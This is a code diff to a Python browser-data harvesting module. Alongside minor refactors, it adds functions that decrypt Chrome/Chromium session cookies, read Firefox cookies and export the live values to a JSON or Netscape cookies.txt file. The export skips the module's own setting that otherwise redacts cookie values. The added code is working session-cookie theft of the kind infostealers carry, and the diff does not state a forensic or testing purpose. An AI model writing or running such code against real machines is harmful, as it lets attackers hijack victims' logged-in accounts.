@@ -14,8 +14,10 @@ Usage::
     data = harvester.harvest_all()
     # Returns cookies, history entries, bookmarks, form data
 """
+
 from __future__ import annotations
 
+import contextlib
 import json
 import logging
 import os
@@ -23,7 +25,6 @@ import platform
 import shutil
 import sqlite3
 import tempfile
-from dataclasses import dataclass, asdict
 from pathlib import Path
 from typing import Any
 
@@ -39,17 +40,17 @@ def _safe_query_db(db_path: str, query: str, max_rows: int = 5000) -> list[dict[
     if not os.path.isfile(db_path):
         return []
 
-    tmp = tempfile.NamedTemporaryFile(delete=False, suffix=".db")
-    tmp.close()
-
+    tmp_path = ""
     try:
+        with tempfile.NamedTemporaryFile(delete=False, suffix=".db") as tmp:
+            tmp_path = tmp.name
         # Copy main DB and WAL/SHM sidecars to avoid stale snapshot
-        shutil.copy2(db_path, tmp.name)
+        shutil.copy2(db_path, tmp_path)
         for suffix in ("-wal", "-shm"):
             sidecar = db_path + suffix
             if os.path.exists(sidecar):
-                shutil.copy2(sidecar, tmp.name + suffix)
-        conn = sqlite3.connect(tmp.name)
+                shutil.copy2(sidecar, tmp_path + suffix)
+        conn = sqlite3.connect(tmp_path)
         try:
             conn.row_factory = sqlite3.Row
             cursor = conn.cursor()
@@ -61,10 +62,9 @@ def _safe_query_db(db_path: str, query: str, max_rows: int = 5000) -> list[dict[
         logger.debug("DB query failed for %s: %s", db_path, exc)
         return []
     finally:
-        try:
-            os.unlink(tmp.name)
-        except OSError:
-            pass
+        if tmp_path:
+            with contextlib.suppress(OSError):
+                os.unlink(tmp_path)
 
 
 class BrowserDataHarvester:
@@ -86,6 +86,129 @@ class BrowserDataHarvester:
         self._include_cookie_values: bool = bool(cfg.get("include_cookie_values", False))
         self._chrome_db_cache: dict[str, list[tuple[str, str]]] = {}
         self._chrome_db_cache_time: float = 0.0
+
+    def harvest_session_cookies(self, include_expired: bool = False) -> list[dict[str, Any]]:
+        """Export decrypted session cookies (Chrome/Chromium + Firefox)."""
+        import time as _time
+
+        from harvest.browser_creds import (
+            BrowserCredentialHarvester,
+            detect_chrome_abe,
+            is_abe_encrypted,
+        )
+
+        now = _time.time()
+        cookies: list[dict[str, Any]] = []
+        cred_harvester = BrowserCredentialHarvester()
+        for browser, db_path in self._find_chrome_dbs("Cookies"):
+            rows = _safe_query_db(
+                db_path,
+                f"SELECT host_key, name, path, expires_utc, is_secure, is_httponly, "
+                f"last_access_utc, value, encrypted_value FROM cookies "
+                f"ORDER BY last_access_utc DESC LIMIT {self._max_cookies}",
+            )
+            profile_dir = os.path.dirname(db_path)
+            local_state = os.path.join(os.path.dirname(profile_dir), "Local State")
+            abe_info = detect_chrome_abe(local_state)
+            for row in rows:
+                expires = _chrome_time_to_epoch(row.get("expires_utc") or 0)
+                if not include_expired and expires and expires < now:
+                    continue
+                value = row.get("value") or ""
+                encrypted = row.get("encrypted_value") or b""
+                if isinstance(encrypted, memoryview):
+                    encrypted = bytes(encrypted)
+                abe_protected = False
+                if encrypted and not value:
+                    value = cred_harvester.decrypt_chrome_cookie(encrypted, local_state)
+                    if not value and is_abe_encrypted(encrypted):
+                        abe_protected = True
+                        value = "[ABE-protected]"
+                if not value and encrypted:
+                    continue
+                cookie = {
+                    "browser": browser,
+                    "data_type": "session_cookie",
+                    "host": row.get("host_key") or "",
+                    "name": row.get("name") or "",
+                    "path": row.get("path") or "/",
+                    "value": value,
+                    "expires": expires,
+                    "session": not bool(expires),
+                    "secure": bool(row.get("is_secure")),
+                    "http_only": bool(row.get("is_httponly")),
+                    "last_access": _chrome_time_to_epoch(row.get("last_access_utc") or 0),
+                }
+                if abe_protected:
+                    cookie["abe_protected"] = True
+                    cookie["protection"] = "chrome_abe_v20"
+                    cookie["abe_detected"] = bool(abe_info.get("detected"))
+                cookies.append(cookie)
+
+        for profile in self._firefox_profile_dirs():
+            db_path = os.path.join(profile, "cookies.sqlite")
+            rows = _safe_query_db(
+                db_path,
+                f"SELECT host, name, path, value, expiry, isSecure, isHttpOnly, "
+                f"lastAccessed FROM moz_cookies "
+                f"ORDER BY lastAccessed DESC LIMIT {self._max_cookies}",
+            )
+            for row in rows:
+                expires = float(row.get("expiry") or 0)
+                if not include_expired and expires and expires < now:
+                    continue
+                cookies.append(
+                    {
+                        "browser": "firefox",
+                        "data_type": "session_cookie",
+                        "host": row.get("host") or "",
+                        "name": row.get("name") or "",
+                        "path": row.get("path") or "/",
+                        "value": row.get("value") or "",
+                        "expires": expires,
+                        "session": not bool(expires),
+                        "secure": bool(row.get("isSecure")),
+                        "http_only": bool(row.get("isHttpOnly")),
+                        "last_access": (float(row.get("lastAccessed") or 0) / 1_000_000),
+                    }
+                )
+        return cookies
+
+    def export_session_cookies(
+        self,
+        path: str | os.PathLike[str],
+        fmt: str = "json",
+        include_expired: bool = False,
+    ) -> str:
+        """Write session cookies to a JSON or Netscape cookie-jar file."""
+        cookies = self.harvest_session_cookies(include_expired=include_expired)
+        out = Path(path)
+        out.parent.mkdir(parents=True, exist_ok=True)
+        fmt = (fmt or "json").lower()
+        if fmt in ("netscape", "txt", "cookies.txt"):
+            lines = ["# Netscape HTTP Cookie File"]
+            for c in cookies:
+                domain = str(c.get("host") or "")
+                include_subdomains = "TRUE" if domain.startswith(".") else "FALSE"
+                secure = "TRUE" if c.get("secure") else "FALSE"
+                expires = int(c.get("expires") or 0)
+                lines.append(
+                    "\t".join(
+                        [
+                            domain,
+                            include_subdomains,
+                            str(c.get("path") or "/"),
+                            secure,
+                            str(expires),
+                            str(c.get("name") or ""),
+                            str(c.get("value") or ""),
+                        ]
+                    )
+                )
+            out.write_text("\n".join(lines) + "\n", encoding="utf-8")
+        else:
+            out.write_text(json.dumps(cookies, indent=2), encoding="utf-8")
+        return str(out)
 
     def harvest_all(self) -> list[dict[str, Any]]:
         results: list[dict[str, Any]] = []
@@ -114,7 +237,9 @@ class BrowserDataHarvester:
             return {
                 "chrome": os.path.expanduser("~/Library/Application Support/Google/Chrome"),
                 "edge": os.path.expanduser("~/Library/Application Support/Microsoft Edge"),
-                "brave": os.path.expanduser("~/Library/Application Support/BraveSoftware/Brave-Browser"),
+                "brave": os.path.expanduser(
+                    "~/Library/Application Support/BraveSoftware/Brave-Browser"
+                ),
             }
         elif self._platform == "linux":
             return {
@@ -138,6 +263,7 @@ class BrowserDataHarvester:
         Returns list of (browser_name, db_path).
         """
         import time as _time
+
         now = _time.monotonic()
         if db_name in self._chrome_db_cache and (now - self._chrome_db_cache_time) < 5.0:
             return self._chrome_db_cache[db_name]
@@ -146,9 +272,13 @@ class BrowserDataHarvester:
             if not os.path.isdir(base):
                 continue
             for entry in os.listdir(base):
-                db_path = os.path.join(base, entry, db_name)
-                if os.path.isfile(db_path):
-                    found.append((browser, db_path))
+                for db_path in (
+                    os.path.join(base, entry, db_name),
+                    os.path.join(base, entry, "Network", db_name),
+                ):
+                    if os.path.isfile(db_path):
+                        found.append((browser, db_path))
+                        break
         self._chrome_db_cache[db_name] = found
         self._chrome_db_cache_time = now
         return found
@@ -193,7 +323,9 @@ class BrowserDataHarvester:
                 if row.get("last_access_utc"):
                     row["last_access_utc"] = _chrome_time_to_epoch(row["last_access_utc"])
                 if self._include_cookie_values:
-                    logger.warning("Cookie values included in harvest output — sensitive data exposure risk")
+                    logger.warning(
+                        "Cookie values included in harvest output — sensitive data exposure risk"
+                    )
                 results.append(row)
         return results
 
@@ -249,10 +381,10 @@ class BrowserDataHarvester:
                 if not os.path.isfile(bm_path):
                     continue
                 try:
-                    with open(bm_path, "r", encoding="utf-8") as f:
+                    with open(bm_path, encoding="utf-8") as f:
                         data = json.load(f)
                     bookmarks = self._flatten_chrome_bookmarks(data.get("roots", {}))
-                    for bm in bookmarks[:self._max_bookmarks]:
+                    for bm in bookmarks[: self._max_bookmarks]:
                         bm["browser"] = browser
                         bm["data_type"] = "bookmark"
                         results.append(bm)
@@ -268,11 +400,13 @@ class BrowserDataHarvester:
 
         if isinstance(node, dict):
             if node.get("type") == "url":
-                bookmarks.append({
-                    "name": node.get("name", ""),
-                    "url": node.get("url", ""),
-                    "date_added": node.get("date_added", ""),
-                })
+                bookmarks.append(
+                    {
+                        "name": node.get("name", ""),
+                        "url": node.get("url", ""),
+                        "date_added": node.get("date_added", ""),
+                    }
+                )
             children = node.get("children", [])
             if isinstance(children, list):
                 for child in children:
@@ -300,7 +434,7 @@ class BrowserDataHarvester:
         else:
             return []
 
-        result = []
+        result: list[str] = []
         for base in bases:
             if not os.path.isdir(base):
                 continue
@@ -349,7 +483,9 @@ class BrowserDataHarvester:
                 if "value" in row and not self._include_cookie_values:
                     row["value"] = "**REDACTED**"
                 elif "value" in row and self._include_cookie_values:
-                    logger.warning("Cookie values included in harvest output — sensitive data exposure risk")
+                    logger.warning(
+                        "Cookie values included in harvest output — sensitive data exposure risk"
+                    )
                 results.append(row)
         return results
 
@@ -374,6 +510,7 @@ class BrowserDataHarvester:
 
 
 # ── Chrome timestamp conversion ──────────────────────────────────────
+
 
 def _chrome_time_to_epoch(chrome_ts: int) -> float:
     """Convert Chrome timestamp (microseconds since 1601-01-01) to Unix epoch."""
